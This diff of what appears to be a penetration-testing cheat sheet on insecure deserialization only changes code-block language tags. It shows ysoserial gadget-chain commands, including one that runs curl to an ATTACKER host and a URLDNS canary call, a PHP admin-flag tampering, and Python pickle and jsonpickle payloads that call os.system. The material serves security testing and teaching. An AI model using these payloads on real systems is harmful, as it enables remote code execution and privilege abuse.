@@ -40,31 +40,31 @@ Insecure deserialization occurs when untrusted serialized data is reconstructed 
 <summary>Java (ysoserial)</summary>
 
 {% code title="Java" overflow="wrap" %}
-```text
+```bash
 java -jar ysoserial.jar CommonsCollections1 "id"
 ```
 {% endcode %}
 
 {% code title="Java" overflow="wrap" %}
-```text
+```bash
 java -jar ysoserial.jar CommonsCollections6 "curl http://ATTACKER"
 ```
 {% endcode %}
 
 {% code title="Java" overflow="wrap" %}
-```text
+```bash
 java -jar ysoserial.jar URLDNS "http://ATTACKER/canary"
 ```
 {% endcode %}
 
 {% code title="Java" overflow="wrap" %}
-```text
+```bash
 java -jar ysoserial.jar Spring1 "id"
 ```
 {% endcode %}
 
 {% code title="Java" overflow="wrap" %}
-```text
+```bash
 java -jar ysoserial.jar Jdk7u21 "id"
 ```
 {% endcode %}
@@ -124,7 +124,7 @@ Modify s:5:"admin";b:0; → s:5:"admin";b:1;
 <summary>Python (pickle)</summary>
 
 {% code title="Python" overflow="wrap" %}
-```text
+```python
 import pickle,os;class E:__reduce__=lambda s:(os.system,('id',));pickle.dumps(E())
 ```
 {% endcode %}
@@ -136,7 +136,7 @@ import pickle,os;class E:__reduce__=lambda s:(os.system,('id',));pickle.dumps(E(
 {% endcode %}
 
 {% code title="Python" overflow="wrap" %}
-```text
+```json
 {"py/reduce":[{"py/function":"os.system"},{"py/tuple":["id"]}]}
 ```
 {% endcode %}
